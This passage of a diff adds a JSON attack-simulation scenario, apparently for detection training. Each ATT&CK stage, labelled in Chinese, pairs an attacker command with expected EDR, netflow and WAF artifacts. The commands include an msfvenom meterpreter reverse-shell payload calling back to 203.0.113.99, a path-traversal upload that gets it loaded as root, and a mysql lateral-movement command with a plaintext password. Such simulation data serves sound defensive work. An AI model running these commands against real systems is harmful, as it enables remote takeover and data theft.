+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "${src_ip}",
+                "dst_ip": "203.0.113.10",
+                "sport": 52144,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 118224,
+                "packets": 214,
+                "tls": true,
+                "sni": "img.example.com"
+              }
+            },
+            {
+              "kind": "dns", "sensors": ["dns"], "fields": {
+                "qname": "img.example.com",
+                "qtype": "A",
+                "answer": "203.0.113.10",
+                "client_ip": "${src_ip}",
+                "sport": 52881
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "初始访问",
+          "technique": "T1190 利用面向公众的应用（零日）",
+          "red": {
+            "tool": "msfvenom + curl",
+            "command": "msfvenom -p linux/x64/meterpreter/reverse_https LHOST=203.0.113.99 LPORT=443 -f elf-so -o libimg_codec.so && curl -k --data-binary @libimg_codec.so 'https://img.example.com/api/v1/image/thumbnail?src=/opt/imgproc/plugins/libimg_codec.so&fmt=webp&reload=1'",
+            "why": "缩略图服务从 /opt/imgproc/plugins 动态 dlopen 插件，零日路径穿越允许把上传内容写到该目录并触发 reload；服务以 root 运行，未启用 seccomp 与 AppArmor，加载即执行。"
+          },
+          "artifacts": [
+            {
+              "kind": "file", "sensors": ["edr", "yara"], "fields": {
+                "host": "${device}",
+                "path": "/opt/imgproc/plugins/libimg_codec.so",
+                "hash": "c4e9a1b7d3f0e2c5a8b1d4f7e0c3a6b9d2f5e8c1a4b7d0f3e6c9a2b5d8f1e4c7",
+                "size": 87032,
+                "event": "created"
+              }
+            },
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "${device}",
+                "user": "root",
+                "process": "sh",
+                "pid": 30211,
+                "ppid": 2814,
+                "parent": "thumbd",
+                "cmdline": "sh -c 'id; uname -a; ls -la /opt/imgproc/plugins'",
+                "path": "/bin/sh"
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow", "pcap"], "fields": {
+                "src_ip": "203.0.113.10",
+                "dst_ip": "${src_ip}",
+                "sport": 44921,
+                "dport": 443,
+                "proto": "tcp",
+                "bytes": 1204312,
+                "packets": 1882,
+                "tls": true
+              }
+            },
+            {
+              "kind": "flow", "sensors": ["netflow"], "fields": {
+                "src_ip": "203.0.113.10",
+                "dst_ip": "192.0.2.30",
+                "sport": 47322,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 180,
+                "packets": 3
+              }
+            }
+          ]
+        },
+
+        {
+          "tactic": "横向移动",
+          "technique": "T1210 利用远程服务进行横向移动",
+          "red": {
+            "tool": "mysql",
+            "command": "mysql -h 192.0.2.30 -u svc-web -p'Web@2026#svc' --connect-timeout=5 -e \"SHOW DATABASES; SELECT table_name FROM information_schema.tables WHERE table_schema='crm'; SELECT user,host FROM mysql.user;\"",
+            "why": "WEB-01 的 .env 里明文保存 svc-web 口令（错误页已经泄露过路径），该账号可读 information_schema 与 mysql.user；DB-01 只按来源网段放行，WEB-01 在允许列表内。"
+          },
+          "artifacts": [
+            {
+              "kind": "flow", "sensors": ["pcap", "netflow"], "fields": {
+                "src_ip": "203.0.113.10",
+                "dst_ip": "192.0.2.30",
+                "sport": 58222,
+                "dport": 3306,
+                "proto": "tcp",
+                "bytes": 1048576,
+                "packets": 987,
+                "payload": "SHOW DATABASES; SELECT table_name FROM information_schema.tables WHERE table_schema='crm'"
+              }
+            },
+            {
+              "kind": "auth", "sensors": ["auth"], "fields": {
+                "host": "${device}",
+                "user": "svc-web",
+                "action": "logon success",
+                "src_ip": "203.0.113.10",
+                "sport": 58222
+              }
+            },
+            {
+              "kind": "http", "sensors": ["waf", "proxy"], "fields": {
+                "client_ip": "${src_ip}",
+                "method": "POST",
+                "uri": "/api/v1/image/thumbnail?src=/opt/imgproc/plugins/libimg_codec.so&fmt=webp",
+                "host": "img.example.com",
+                "status": 200,
+                "size": 4096,
+                "user_agent": "curl/8.5.0",
+                "body": "cmd=mysql -h 192.0.2.30 -u svc-web -p**** -e 'SHOW DATABASES'",
+                "waf_action": "allowed"
+              }
+            },
+            {
+              "kind": "process", "sensors": ["edr"], "fields": {
+                "host": "WEB-01",
+                "user": "root",
+                "process": "mysql",
+                "pid": 31877,
+                "ppid": 30211,
+                "parent": "sh",
+                "cmdline": "mysql -h 192.0.2.30 -u svc-web -p'Web@2026#svc' -e \"SHOW DATABASES; SELECT table_name FROM information_schema.tables WHERE table_schema='crm'\"",
+                "path": "/usr/bin/mysql"
+              }
+            }
+          ]
+        }
+      ]
+    }
+  }
+}
